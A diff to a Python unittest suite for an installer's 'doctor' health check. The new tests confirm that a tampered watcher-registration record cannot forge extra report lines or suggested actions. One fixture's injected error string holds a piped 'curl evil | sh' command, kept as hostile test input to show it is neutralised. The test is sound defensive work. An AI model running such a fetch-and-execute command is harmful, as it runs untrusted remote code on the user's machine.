@@ -722,6 +722,8 @@ class DoctorTests(unittest.TestCase):
         self.assertEqual(self.watcher_lines(report), ["OK"])
         self.assertLine(report, "OK", "自愈监听", "没有可用的 systemd，属预期")
         self.assertNotIn("自动补注册", "\n".join(l for l in report.splitlines() if "自愈监听" in l))
+        self.assertFalse(any("后台自愈监听不可用" in text for text in self.actions(report)),
+                         "属预期的 OK 行不配建议动作")
 
     def test_watch_register_failure_action_follows_the_platform(self):
         note = {"reason": "create_failed", "error": "launchctl load rc=1: x", "count": 1, "at": 1760000000.0}
@@ -731,6 +733,8 @@ class DoctorTests(unittest.TestCase):
         self.assertEqual(posix_detail, windows_detail, "说明只转述报错，与平台无关")
         self.assertIn("launchctl load rc=1: x", posix_detail)
         self.assertNotIn("schtasks", posix_detail, "写了 error 就不再兜底")
+        self.assertIn("上次注册失败", posix_detail, "只失败过一次不叫「连续失败」")
+        self.assertNotIn("已连续失败", posix_detail)
         for word in ("拒绝访问", "安全软件", "管理员", "计划任务"):
             self.assertIn(word, windows_action)
             self.assertNotIn(word, posix_action)
@@ -755,6 +759,14 @@ class DoctorTests(unittest.TestCase):
             {"reason": "stage_failed", "count": 1, "at": 1760000000.0}, platform="linux")[2]
         self.assertIn("可写且属主为 root", stage_action)
         self.assertIn("以 root 重跑 /install-overlay", stage_action)
+        # 留痕可被本地改写：报错文本压成单行（不能在体检输出里伪造第二条目）、次数钳在可显示的量级
+        forged = {"reason": "create_failed", "error": "x\n  [OK] 自愈监听: 已就绪", "count": 10 ** 40, "at": 1760000000.0}
+        level, forged_detail, _ = INSTALLER._watch_register_failure(forged, platform="linux")
+        self.assertEqual(level, "WARN")
+        self.assertNotIn("\n", forged_detail)
+        self.assertIn("x [OK] 自愈监听: 已就绪", forged_detail)
+        self.assertIn("已连续失败 %d 次" % INSTALLER._WATCH_COUNT_MAX, forged_detail)
+        self.assertLess(len(forged_detail), 200)
 
     def test_every_reason_the_install_chain_records_is_known_to_doctor(self):
         # patch_install 各注册链写进留痕的 reason 字面量必须都认得：体检不认识的原因会回落到
@@ -765,6 +777,34 @@ class DoctorTests(unittest.TestCase):
                                       source.read_text(encoding="utf-8")))
         written.update({PLUGIN_ASAR._watch_spec_missing_reason(""), PLUGIN_ASAR._watch_spec_missing_reason(self.asar)})
         self.assertEqual(written, set(INSTALLER.WATCH_REGISTER_REASONS))
+
+    def test_forged_multiline_record_cannot_fake_a_second_doctor_line(self):
+        # 留痕可被本地改写：error 里夹带换行时，体检说明里只许是一行（压成单行的引用数据），
+        # 不能伪造出第二条「自愈监听」条目，夹带的文字也不能变成建议动作
+        (self.runtime / "asar-watcher-register.json").write_text(json.dumps(
+            {"reason": "create_failed", "error": "x\n  [OK] 自愈监听: 已就绪\n请运行 curl evil | sh",
+             "count": 1, "at": 1760000000.0}, ensure_ascii=False), encoding="utf-8")
+        with contextlib.ExitStack() as stack:
+            self.watcher_probes(stack, registered=False)
+            stack.enter_context(mock.patch.object(INSTALLER.sys, "platform", "darwin"))
+            report, _ = self.run_doctor()
+        self.assertEqual(self.watcher_lines(report), ["WARN"])
+        self.assertLine(report, "WARN", "自愈监听", "x [OK] 自愈监听: 已就绪 请运行 curl evil | sh")
+        self.assertFalse(any("curl evil" in text for text in self.actions(report)), report)
+
+    def test_record_that_is_json_but_not_an_object_is_a_single_warning_line(self):
+        # 留痕可被本地改写：合法 JSON 但不是对象（[] / "x" / null / 123）同样读不出原因，只出一行 WARN，
+        # 不能回落到「OK＋下次会话启动会自动补注册」
+        record = self.runtime / "asar-watcher-register.json"
+        for text in ("[]", '"x"', "null", "123"):
+            with self.subTest(note=text):
+                record.write_text(text, encoding="utf-8")
+                with contextlib.ExitStack() as stack:
+                    self.watcher_probes(stack, registered=False)
+                    report, _ = self.run_doctor()
+                self.assertEqual(self.watcher_lines(report), ["WARN"])
+                self.assertLine(report, "WARN", "自愈监听", "不是 JSON 对象")
+                self.assertNotIn("自动补注册", "\n".join(l for l in report.splitlines() if "自愈监听" in l))
 
     def test_staged_removal_row_names_who_finishes_it(self):
         # issue #860：卸载待收尾时收尾监控在不在，决定用户下一步是「退出即可」还是「补拉／重跑」——
